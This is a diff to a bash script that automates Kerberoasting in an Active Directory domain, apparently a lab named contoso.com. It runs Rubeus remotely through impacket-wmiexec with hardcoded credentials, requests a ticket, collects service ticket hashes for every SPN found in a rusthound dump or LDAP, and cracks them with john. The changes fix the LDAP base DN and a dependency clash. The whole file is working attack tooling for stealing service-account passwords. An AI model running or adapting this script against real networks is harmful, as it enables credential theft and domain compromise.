@@ -1,8 +1,8 @@
 #!/usr/bin/env bash
 # Roast EVERY roastable SPN (discovered from the rusthound dump -- Rubeus's
 # own all-mode LDAP search errors on this host), crack each independently,
-# and report which cracked / which didn't. Tunnel to DC01 is down, so the
-# roast is driven through PC01 (correct clock) over WinRM with the WinRM user's creds.
+# and report which cracked / which didn't. Rubeus is driven on PC01 over WinRM
+# with the WinRM user's creds.
 #
 # Per-SPN technique (verified working): asktgt (with -f) -> kirbi, then
 # kerberoast /spn:... /ticket:<ABS binary .kirbi> -> $krb5tgs$ hash -> john.
@@ -10,6 +10,7 @@ set -u
 
 PC01="192.168.185.141"
 DC="DC01.contoso.com"
+DOMAIN="contoso.com"
 USER="user1"
 PASS='Password123'
 RUBEUS='C:\Users\user2\Documents\rubeus.exe'
@@ -19,11 +20,14 @@ CREDS="$USER:$PASS@$PC01"
 USERS_JSON="${USERS_JSON:-/home/kali/shares/contoso_users.json}"
 WORK="$(mktemp -d)"
 
-run() { impacket-wmiexec "$CREDS" "$1" 2>&1 | tr -d '\r'; }
+# PYTHONNOUSERSITE keeps impacket on the distro pyOpenSSL/cryptography pair so a
+# pip-installed cryptography in ~/.local (ABI-incompatible with distro pyOpenSSL,
+# dies at lib.GEN_EMAIL) can't break the run.
+run() { PYTHONNOUSERSITE=1 impacket-wmiexec "$CREDS" "$1" 2>&1 | tr -d '\r'; }
 
 echo "[*] refreshing TGT for $USER"
 run "$PS -c \"Remove-Item '$TGT' -ErrorAction SilentlyContinue\""
-run "$RUBEUS asktgt /user:$USER /password:$PASS /domain:contoso.com /dc:$DC /nowrap /outfile:$TGT" \
+run "$RUBEUS asktgt /user:$USER /password:$PASS /domain:$DOMAIN /dc:$DC /nowrap /outfile:$TGT" \
   | grep -aiE "KRB-ERROR|Error|written" | sed 's/^/    /'
 if ! run "$PS -c \"if(Test-Path '$TGT'){(Get-Item '$TGT').Length}else{0}\"" | grep -qE '^\s*[0-9]{3,}'; then
   echo "[!] no TGT"; exit 1
@@ -47,8 +51,8 @@ PY
 else
   echo "[*] SPN source: live LDAP on $DC"
   [ -n "${USERS_JSON:-}" ] && echo "    [!] $USERS_JSON not readable - using LDAP"
-  DCS="$(printf '%s' "$DC" | grep -o '\.' | wc -l)"
-  BASE="$(printf '%s' "$DC" | awk -F. -v n="$DCS" '{for(i=2;i<=NF;i++) printf "%sDC=%s", (i>2?",":""), $i}')"
+  DCS="$(printf '%s' "$DOMAIN" | grep -o '\.' | wc -l)"
+  BASE="$(printf '%s' "$DOMAIN" | awk -F. -v n="$DCS" '{for(i=1;i<=NF;i++) printf "%sDC=%s", (i>1?",":""), $i}')"
   PSF="$(mktemp)"; OUT="$(mktemp)"
   cat > "$PSF" <<PSEOF
 \$root = New-Object System.DirectoryServices.DirectoryEntry("LDAP://$DC/$BASE", "$USER", "$PASS")
